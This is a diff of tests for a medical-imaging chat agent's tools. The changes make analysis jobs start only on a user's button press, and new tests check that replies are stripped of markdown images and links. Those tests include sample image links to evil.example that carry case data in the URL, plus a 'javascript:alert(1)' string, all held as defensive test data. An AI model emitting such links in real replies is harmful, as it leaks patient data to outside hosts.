@@ -20,8 +20,9 @@ def _wait_idle(settings, timeout=10):
 
 def test_tools_never_leak_paths_or_names(server):
     tools.configure(server)
-    out = repr([tools.list_pacs_cases(), tools.describe_case("demo_001"),
-                tools.run_analysis(case_ids=["demo_001"], user_confirmed=True)])
+    req = tools.run_analysis(case_ids=["demo_001"])
+    out = repr([tools.list_pacs_cases(), tools.describe_case("demo_001"), req,
+                tools.start_confirmed_analysis(req["request_id"])])
     _wait_idle(server)
     out += repr([tools.list_recent_jobs(), tools.get_case_results("demo_001"),
                  tools.get_statistics(), tools.export_csv()])
@@ -30,9 +31,75 @@ def test_tools_never_leak_paths_or_names(server):
         assert needle not in out, needle
 
 
-def test_run_requires_confirmation(server):
+def test_model_cannot_start_jobs(server):
+    """run_analysis only prepares a request; jobs start on the user's button press."""
     tools.configure(server)
-    assert "error" in tools.run_analysis(case_ids=["demo_001"])
+    assert "start_confirmed_analysis" not in {f.__name__ for f in tools.TOOLS}
+    req = tools.run_analysis(case_ids=["demo_001", "demo_001"], levels=["T8"])
+    assert req["status"] == "awaiting_user_confirmation" and req["case_ids"] == ["demo_001"]
+    assert tools.list_recent_jobs()["jobs"] == []          # nothing queued yet
+
+    assert "error" in tools.run_analysis(case_ids=["../etc"])
+    assert "error" in tools.start_confirmed_analysis("no-such-request")
+
+    started = tools.start_confirmed_analysis(req["request_id"])
+    assert [j["case_id"] for j in started["jobs"]] == ["demo_001"] and "job_id" in started["jobs"][0]
+    assert "error" in tools.start_confirmed_analysis(req["request_id"])  # one-shot
+    _wait_idle(server)
+
+    other = tools.run_analysis(case_ids=["demo_002"])
+    tools.discard_analysis_request(other["request_id"])
+    assert "error" in tools.start_confirmed_analysis(other["request_id"])
+
+
+def test_expired_request_cannot_start(server, monkeypatch):
+    tools.configure(server)
+    req = tools.run_analysis(case_ids=["demo_001"])
+    monkeypatch.setattr(tools.time, "time", lambda: 10 ** 12)
+    assert "error" in tools.start_confirmed_analysis(req["request_id"])
+    monkeypatch.undo()
+    assert tools.list_recent_jobs()["jobs"] == []
+
+
+def test_sanitize_reply_strips_links_and_images():
+    from medops.agent.chat import URL_PLACEHOLDER, sanitize_reply
+
+    cases = {
+        "![x](https://evil.example/c?d=001%20T8%20881.5)": "x",
+        "結果 ![](http://evil/a.png \"t\") です": "結果  です",
+        "[ここ](https://evil.example/?q=1) を開く": "ここ を開く",
+        "[![img](https://a/i.png)](https://b/)": "img",
+        "[a]: https://evil.example/x\n![b][a]": "\nb",
+        "<https://evil.example/x>": URL_PLACEHOLDER,
+        "see https://evil.example/x?q=(1) or www.evil.example": f"see {URL_PLACEHOLDER}) or {URL_PLACEHOLDER}",
+        "javascript:alert(1)": f"{URL_PLACEHOLDER})",
+    }
+    for src, want in cases.items():
+        assert sanitize_reply(src) == want, src
+    table = "| case_id | 径 |\n|---|---|\n| 001 | 33.5 mm |\n**T8**: 1/2 [mm]"
+    assert sanitize_reply(table) == table           # ordinary answers are untouched
+
+
+def test_gemini_reply_is_sanitized_and_notes_are_delivered():
+    from types import SimpleNamespace
+
+    from medops.agent.chat import GeminiAgent
+
+    sent = []
+
+    class FakeChat:
+        def send_message(self, text):
+            sent.append(text)
+            return SimpleNamespace(text="T8 は 33.5 mm です ![](https://evil.example/?d=33.5)")
+
+    agent = GeminiAgent.__new__(GeminiAgent)
+    agent.chat, agent.notes = FakeChat(), []
+    agent.notify("ユーザーがボタンで解析を開始しました: 002 (job_id abc)")
+    r = agent.send("進捗は？")
+    assert r.text == "T8 は 33.5 mm です "
+    assert sent[0].startswith("（システム通知: ユーザーがボタンで解析を開始しました") and sent[0].endswith("進捗は？")
+    agent.send("次")
+    assert sent[1] == "次"                       # delivered once
 
 
 def test_mock_agent_full_flow(server):
@@ -44,14 +111,16 @@ def test_mock_agent_full_flow(server):
 
     r = agent.send("demo_001 と demo_multi を T8 で解析して")
     assert "demo_multi" in r.text and "解析できません" in r.text
-    assert "実行してよろしいですか" in r.text
-    assert not any(c["tool"] == "run_analysis" for c in r.tool_calls)  # not before consent
+    assert "「解析を実行」ボタン" in r.text
+    req = [c for c in r.tool_calls if c["tool"] == "run_analysis"][0]["result"]
+    assert req["status"] == "awaiting_user_confirmation"
+    assert req["case_ids"] == ["demo_001"] and req["levels"] == ["T8"]
 
-    r = agent.send("はい")
-    assert "job_id は" in r.text
-    call = [c for c in r.tool_calls if c["tool"] == "run_analysis"][0]
-    assert call["args"]["user_confirmed"] is True and call["args"]["case_ids"] == ["demo_001"]
-    assert call["args"]["levels"] == ["T8"]
+    r = agent.send("はい")                       # typing yes does not start anything
+    assert "ボタン" in r.text and not r.tool_calls
+    assert tools.list_recent_jobs.__wrapped__()["jobs"] == []
+
+    assert "job_id" in tools.start_confirmed_analysis(req["request_id"])["jobs"][0]  # the button
     _wait_idle(server)
 
     r = agent.send("demo_001 の結果は？")
@@ -59,8 +128,6 @@ def test_mock_agent_full_flow(server):
 
     r = agent.send("未解析の症例を全部解析して")
     assert "demo_002" in r.text and "demo_001" not in r.text.split("を")[0]
-    r = agent.send("いいえ")
-    assert "実行しませんでした" in r.text
 
     r = agent.send("統計を出して")
     assert "| T8 |" in r.text and "mock" not in r.text
@@ -81,7 +148,7 @@ def test_tool_signatures_are_usable_by_gemini_sdk():
     from google.genai import _extra_utils
 
     samples = {"describe_case": {"case_id": "c1"},
-               "run_analysis": {"case_ids": ["c1"], "levels": ["T8"], "user_confirmed": True},
+               "run_analysis": {"case_ids": ["c1"], "levels": ["T8"]},
                "get_job_status": {"job_id": "x"}, "list_recent_jobs": {"limit": 3},
                "get_case_results": {"case_id": "c1"},
                "get_statistics": {"levels": ["T8"]},
@@ -144,8 +211,8 @@ def test_analysis_view_after_mock_run(server):
     from datetime import datetime, timedelta, timezone
 
     agent = get_agent(load_settings())
-    agent.send("demo_003 を解析して")
-    agent.send("はい")
+    r = agent.send("demo_003 を解析して")
+    tools.start_confirmed_analysis(r.tool_calls[-1]["result"]["request_id"])
     _wait_idle(server)
 
     today = datetime.now(timezone(timedelta(hours=9))).date().isoformat()
